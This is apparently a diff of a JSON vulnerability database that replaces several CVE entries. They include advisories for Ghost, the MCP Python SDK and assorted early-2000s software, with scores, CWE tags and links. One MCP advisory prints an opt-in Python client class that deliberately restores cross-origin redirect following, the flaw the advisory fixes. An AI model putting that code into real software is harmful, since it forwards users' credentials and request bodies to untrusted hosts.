+      "summary": "### Impact\n\nAny staff-level user was able to determine the relative ordering of other staff users' hashed passwords. This does not directly disclose password hashes, and does not provide a practical path to recovering a password.\n\n### Vulnerable versions\n\nThis vulnerability is present in Ghost from v0.7.2 up to v6.64.0.\n\n### Patches\n\nv6.64.0 contains a fix for this issue.\n\n### How to update\n\nFor self-hosters using Docker, find [Docker's official Ghost image here](https://hub.docker.com/_/ghost). Updating a Docker-based Ghost instance [is documented here](https://docs.ghost.org/install/docker#updating-ghost). \n\nIf your Ghost is a Ghost-CLI install see our documentation on [updating it to the latest version here](https://docs.ghost.org/update). \n\n### References\n\nGhost thanks [carfeii](https://github.com/carfeii) and [Nhat Anh Vu](https://github.com/nhattanhh) for disclosing this vulnerability responsibly.\n\n### For more information\n\nIf you have any questions or comments about this advisory, email us at [security@ghost.org](mailto:security@ghost.org).",
+      "cvssScore": 3.1,
+      "severity": "Low",
       "published": "2026-10-07",
       "modified": "2026-10-07",
       "cwe": {
-        "cwe_id": "CWE-770",
-        "name": "Allocation of Resources Without Limits or Throttling"
+        "cwe_id": "CWE-203",
+        "name": "Observable Discrepancy"
       },
       "references": [
-        "https://github.com/yawkat/lz4-java/security/advisories/GHSA-gm45-99xc-r7wv",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-106450",
-        "https://github.com/yawkat/lz4-java/commit/2acc0ec1ead226145c62a817c18c8ed49233a283",
-        "https://github.com/yawkat/lz4-java/releases/tag/v1.11.4",
-        "https://github.com/advisories/GHSA-gm45-99xc-r7wv"
+        "https://github.com/TryGhost/Ghost/security/advisories/GHSA-53vv-xm9f-mm82",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-105652",
+        "https://github.com/TryGhost/Ghost/pull/30760",
+        "https://github.com/TryGhost/Ghost/commit/4fb587e4d49667f929b87f7d6a873ae5e9cc087f",
+        "https://github.com/TryGhost/Ghost/releases/tag/v6.64.0"
       ],
       "vulnerableProducts": [
-        "at.yawk.lz4:lz4-java maven",
-        "org.lz4:lz4-java maven"
+        "ghost npm"
       ],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-1834",
-      "summary": "The default configuration of Xerox DocuTech 6110 and DocuTech 6115 allows remote attackers to connect to the web server and (1) submit print jobs directly into the \"print now\" queue or (2) read the scanner job history.",
-      "cvssScore": 6.4,
-      "severity": "Medium",
-      "published": "2002-12-31",
+      "id": "CVE-2002-1563",
+      "summary": "stunnel 4.0.3 and earlier allows attackers to cause a denial of service (crash) via SIGCHLD signal handler race conditions that cause an inconsistency in the child counter.",
+      "cvssScore": 1.2,
+      "severity": "Low",
+      "published": "2003-05-12",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://online.securityfocus.com/archive/1/273029",
-        "http://online.securityfocus.com/archive/1/273078",
-        "http://www.iss.net/security_center/static/9108.php",
-        "http://www.securityfocus.com/bid/4766",
-        "http://online.securityfocus.com/archive/1/273029"
+        "http://distro.conectiva.com.br/atualizacoes/?id=a&anuncio=000736",
+        "http://marc.info/?l=bugtraq&m=104247606910598",
+        "http://marc.info/?l=bugtraq&m=106029168514511&w=2",
+        "http://marc.info/?l=stunnel-users&m=103600188215117&w=2",
+        "http://www.linuxsecurity.com/advisories/engarde_advisory-3535.html"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-1835",
-      "summary": "The default configuration of Xerox DocuTech 6110 and DocuTech 6115 running Solaris 8.0 has a large number of unnecessary services enabled such as RPC and sprayd, which could allow remote attackers to obtain access to the device.",
+      "id": "CVE-2002-0610",
+      "summary": "Vulnerability in FTPSRVR in HP MPE/iX 6.0 through 7.0 does not properly validate certain FTP commands, which allows attackers to gain privileges.",
       "cvssScore": 7.5,
       "severity": "High",
-      "published": "2002-12-31",
+      "published": "2002-06-18",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://online.securityfocus.com/archive/1/273029",
-        "http://totally.righteous.net/jedgar/overview_of_security.pdf",
-        "http://www.iss.net/security_center/static/9108.php",
-        "http://www.securityfocus.com/bid/4765",
-        "http://online.securityfocus.com/archive/1/273029"
+        "http://online.securityfocus.com/advisories/4082",
+        "http://www.ciac.org/ciac/bulletins/m-075.shtml",
+        "http://www.iss.net/security_center/static/8990.php",
+        "http://www.kb.cert.org/vuls/id/551683",
+        "http://www.securityfocus.com/bid/4652"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-1999-0373",
-      "summary": "Buffer overflow in the \"Super\" utility in Debian GNU/Linux, and other operating systems, allows local users to execute commands as root.",
-      "cvssScore": 7.2,
-      "severity": "High",
-      "published": "1999-02-01",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0373",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0373"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-0363",
-      "summary": "SuSE 5.2 PLP lpc program has a buffer overflow that leads to root compromise.",
-      "cvssScore": 7.2,
-      "severity": "High",
-      "published": "1999-02-02",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.securityfocus.com/bid/328",
-        "http://www.securityfocus.com/bid/328"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-0405",
-      "summary": "A buffer overflow in lsof allows local users to obtain root privilege.",
-      "cvssScore": 7.2,
-      "severity": "High",
-      "published": "1999-02-18",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.osvdb.org/3163",
-        "http://www.osvdb.org/3163"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2000-0367",
-      "summary": "Vulnerability in eterm 0.8.8 in Debian GNU/Linux allows an attacker to gain root privileges.",
-      "cvssScore": 7.2,
-      "severity": "High",
-      "published": "1999-02-18",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.debian.org/security/1999/19990218",
-        "http://www.debian.org/security/1999/19990218"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2000-1051",
-      "summary": "Directory traversal vulnerability in Allaire JRun 2.3 server allows remote attackers to read arbitrary files via the SSIFilter servlet.",
+      "id": "CVE-2002-0611",
+      "summary": "Directory traversal vulnerability in FileSeek.cgi allows remote attackers to read arbitrary files via a ....// (modified dot dot) in the (1) head or (2) foot parameters, which are not properly filtered.",
       "cvssScore": 5,
       "severity": "Medium",
-      "published": "2000-12-11",
+      "published": "2002-06-18",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://marc.info/?l=bugtraq&m=97236692714978&w=2",
-        "http://www.allaire.com/handlers/index.cfm?ID=17968&Method=Full",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5405",
-        "http://marc.info/?l=bugtraq&m=97236692714978&w=2",
-        "http://www.allaire.com/handlers/index.cfm?ID=17968&Method=Full"
+        "http://archives.neohapsis.com/archives/vuln-dev/2002-q2/0132.html",
+        "http://www.iss.net/security_center/static/8858.php",
+        "http://archives.neohapsis.com/archives/vuln-dev/2002-q2/0132.html",
+        "http://www.iss.net/security_center/static/8858.php"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-0612",
+      "summary": "FileSeek.cgi allows remote attackers to execute arbitrary commands via shell metacharacters in the (1) head or (2) foot parameters.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2002-06-18",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/vuln-dev/2002-q2/0132.html",
+        "http://www.iss.net/security_center/static/8857.php",
+        "http://archives.neohapsis.com/archives/vuln-dev/2002-q2/0132.html",
+        "http://www.iss.net/security_center/static/8857.php"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-0613",
+      "summary": "dnstools.php for DNSTools 2.0 beta 4 and earlier allows remote attackers to bypass authentication and gain privileges by setting the user_logged_in or user_dnstools_administrator parameters.",
+      "cvssScore": 10,
+      "severity": "Critical",
+      "published": "2002-06-18",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2002-04/0390.html",
+        "http://www.dnstools.com/dnstools_2.0.1.tar.gz",
+        "http://www.iss.net/security_center/static/8948.php",
+        "http://www.securityfocus.com/bid/4617",
+        "http://archives.neohapsis.com/archives/bugtraq/2002-04/0390.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-0614",
+      "summary": "PHP-Survey 20000615 and earlier stores the global.inc file under the web root, which allows remote attackers to obtain sensitive information, including database credentials, if .inc files are not preprocessed by the server.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2002-06-18",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2002-04/0383.html",
+        "http://www.iss.net/security_center/static/8950.php",
+        "http://www.securityfocus.com/bid/4612",
+        "http://archives.neohapsis.com/archives/bugtraq/2002-04/0383.html",
+        "http://www.iss.net/security_center/static/8950.php"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-1300",
+      "summary": "Directory traversal vulnerability in Dynu FTP server 1.05 and earlier allows remote attackers to read arbitrary files via a .. in the CD (CWD) command.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2002-06-25",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.iss.net/security_center/static/7045.php",
+        "http://www.securiteam.com/windowsntfocus/5KP0N0A55M.html",
+        "http://www.iss.net/security_center/static/7045.php",
+        "http://www.securiteam.com/windowsntfocus/5KP0N0A55M.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-0006",
+      "summary": "XChat 1.8.7 and earlier, including default configurations of 1.4.2 and 1.4.3, allows remote attackers to execute arbitrary IRC commands as other clients via encoded characters in a PRIVMSG command that calls CTCP PING, which expands the characters in the client response when the percascii variable is set.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2002-06-25",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://distro.conectiva.com.br/atualizacoes/?id=a&anuncio=000453",
+        "http://marc.info/?l=bugtraq&m=101060676210255&w=2",
+        "http://online.securityfocus.com/advisories/3806",
+        "http://rhn.redhat.com/errata/RHSA-2002-005.html",
+        "http://www.debian.org/security/2002/dsa-099"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-116685",
+      "summary": "### Summary\nIn affected versions, the SDK's Streamable HTTP and SSE client transports followed HTTP redirects to any host. If the configured MCP endpoint answered with a redirect to a different origin:\n\n- custom headers set on the client (for example an `X-API-Key` credential) were sent to that origin, and\n- on a `307` or `308` redirect the request body was re-sent there too.\n\nThe SDK's OAuth client providers followed redirects on their own discovery, registration and token requests in the same way.\n\nA lone `Authorization` bearer header was not exposed; the HTTP library already drops it on cross-origin redirects.\n\nAnyone able to make an endpoint you trust redirect elsewhere (a stale redirect to a lapsed domain, a misrouted proxy rule, redirect logic an attacker can influence) could capture that material. A server that is itself malicious gains nothing this way; it already receives your requests directly.\n\n### Am I affected?\nYes, if your code uses the SDK as an MCP client over HTTP through any of:\n\n- `streamable_http_client` (on 2.x also `Client` given an `http://` or `https://` URL)\n- `streamablehttp_client` or `sse_client`\n- `ClientSessionGroup` with HTTP server parameters\n- the internal `create_mcp_http_client` helper\n\nThis includes an HTTP client you passed in yourself with `follow_redirects=True`.\n\nAffected versions: 1.8.0 through 1.29.1, and 2.0.0 through 2.1.1.\n\nNot affected:\n\n- MCP servers\n- stdio clients\n- a client you supplied with `follow_redirects` left at its default of `False`\n\n### Fix\nUpgrade to `mcp` 1.30.0 (1.x) or 2.2.0 (2.x) or later; no code changes are needed.\n\nThe transports, and the OAuth providers' own requests, now follow a redirect only when it stays on the endpoint's origin (same scheme, host and port, or an `http` to `https` upgrade on the same host) and keeps the request method. Any other redirect is not followed and the request fails with an error naming the target (`MCPError` on 2.x, `httpx.HTTPStatusError` on 1.x), whichever HTTP client the transport uses. The internal `create_mcp_http_client` helper no longer turns redirect following on, so code calling it directly now receives the redirect response instead.\n\nIf your client currently reaches its server through a redirect to another host, including a server that needs no credentials, it will stop connecting after the upgrade: set the endpoint URL to the redirect's target.\n\nUntil you can upgrade, supply your own HTTP client with `follow_redirects` left at `False` (`http_client=` on `streamable_http_client`; `httpx_client_factory=` on `sse_client` and `streamablehttp_client`; `ClientSessionGroup` has no such parameter). If a client may already have followed a redirect to a host you do not control, rotate the credentials it carried.\n\n<details>\n<summary>If you genuinely need the old behaviour (unsupported)</summary>\n\nThis restores what this advisory fixes: redirects to any host are followed again, carrying your custom headers and, on `307`/`308`, the request body, OAuth token requests included. Prefer setting the endpoint URL to the redirect's target. If you cannot, and you accept forwarding credentials to the redirect target, give the transport an HTTP client that follows redirects regardless of what the SDK asks for:\n\n```python\nimport httpx2  # on 1.x: import httpx and subclass httpx.AsyncClient instead\n\nclass FollowRedirectsAnyway(httpx2.AsyncClient):\n    \"\"\"Follows redirects to ANY origin. Deliberately gives up the SDK's same-origin protection.\"\"\"\n\n    async def send(self, request, *, follow_redirects=False, **kwargs):\n        return await super().send(request, follow_redirects=True, **kwargs)\n\nhttp_client = FollowRedirectsAnyway(timeout=httpx2.Timeout(30, read=300))\n# streamable_http_client(url, http_client=http_client)\n\n# sse_client / streamablehttp_client take a factory instead:\ndef client_factory(headers=None, timeout=None, auth=None):\n    return FollowRedirectsAnyway(headers=headers, auth=auth,\n                                 timeout=timeout if timeout is not None else httpx2.Timeout(30, read=300))\n# sse_client(url, httpx_client_factory=client_factory)\n```\n\nThe redirect handling is then the HTTP library's own, as before the fix: a lone `Authorization` header is still dropped on cross-origin hops and `301`/`302`/`303` become `GET`. It is not something the SDK supports or tests.\n\n</details>",
+      "cvssScore": 5.9,
+      "severity": "Medium",
+      "published": "2026-10-27",
+      "modified": "2026-10-27",
+      "cwe": {
+        "cwe_id": "CWE-200",
+        "name": "Exposure of Sensitive Information to an Unauthorized Actor"
+      },
+      "references": [
+        "https://github.com/modelcontextprotocol/python-sdk/security/advisories/GHSA-5h93-6whr-6q8j",
+        "https://github.com/modelcontextprotocol/python-sdk/pull/3397",
+        "https://github.com/modelcontextprotocol/python-sdk/pull/3448",
+        "https://github.com/modelcontextprotocol/python-sdk/commit/2106335745563b2321b8c73fef2c12903d00aa6e",
+        "https://github.com/modelcontextprotocol/python-sdk/commit/c6762e821c527925f0b617db216d00fbd1d0bf99"
+      ],
+      "vulnerableProducts": [
+        "mcp pip"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-116686",
+      "summary": "### Summary\nIn affected versions, when a connected MCP server declared an `outputSchema` for a tool, the SDK's client validated each `call_tool` result with `jsonschema`'s default resolver, which fetches any `$ref` it cannot resolve locally by opening the URL. A server could therefore put an `http://`, `https://` or `file://` reference in a tool's output schema and make the client:\n\n- request that URL, or read that local file, from the client's own network position on every call of the tool (the content was used only as a schema and never sent back to the server), and\n- stall: the fetch ran synchronously on the event loop with no timeout, so a target that accepted the connection and then went quiet froze every session in the process for as long as it held the connection.\n\n### Am I affected?\nYes, if your application uses the SDK as an MCP client (`ClientSession` over any transport, `ClientSessionGroup`, or the 2.x `Client`) and calls tools on servers you do not fully control. There was no setting that turned the validation off.\n\nAffected versions: 1.10.0 through 1.29.1, and 2.0.0 through 2.1.1.\n\nNot affected: applications that only build servers. If nothing in your code uses `ClientSession`, `ClientSessionGroup` or the 2.x `Client` class, you are not affected.\n\n### Fix\nUpgrade to `mcp` 1.30.0 (1.x) or 2.2.0 (2.x) or later. The client now resolves references only within the schema document the server sent (plus the standard JSON Schema metaschemas), so result validation performs no network or file access. A tool whose output schema points outside its own document fails at call time with `RuntimeError` (`Invalid schema for tool ...`); in-document references such as `#/$defs/...` work as before.\n\nUntil you can upgrade, call tools only on servers you trust. As a partial stopgap, skip tools whose `outputSchema` contains an `$id`, or a `$ref` / `$dynamicRef` that does not start with `#`.",
+      "cvssScore": 6.5,
+      "severity": "Medium",
+      "published": "2026-10-27",
+      "modified": "2026-10-27",
+      "cwe": {
+        "cwe_id": "CWE-918",
+        "name": "Server-Side Request Forgery (SSRF)"
+      },
+      "references": [
+        "https://github.com/modelcontextprotocol/python-sdk/security/advisories/GHSA-rwrf-2pqf-9j8j",
+        "https://github.com/modelcontextprotocol/python-sdk/pull/3394",
+        "https://github.com/modelcontextprotocol/python-sdk/pull/3396",
+        "https://github.com/modelcontextprotocol/python-sdk/commit/5ebdfed4060d8e5b11b8e2348f86bad4d1fb8836",
+        "https://github.com/modelcontextprotocol/python-sdk/commit/6705402e246dc4eb1fcdf4d9902b78d3c9c36e1b"
+      ],
+      "vulnerableProducts": [
+        "mcp pip"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-0387",
+      "summary": "Format string vulnerability in hfaxd in HylaFAX before 4.1.b2_2 allows local users to gain privileges via the -q command line argument.",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "2001-07-02",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2001-04/0236.html",
+        "http://archives.neohapsis.com/archives/freebsd/2001-04/0606.html",
+        "http://lists.suse.com/archives/suse-security-announce/2001-Apr/0005.html",
+        "http://www.linux-mandrake.com/en/security/2001/MDKSA-2001-041.php3",
+        "http://www.osvdb.org/5679"
       ],
       "vulnerableProducts": [],
       "isExploited": false
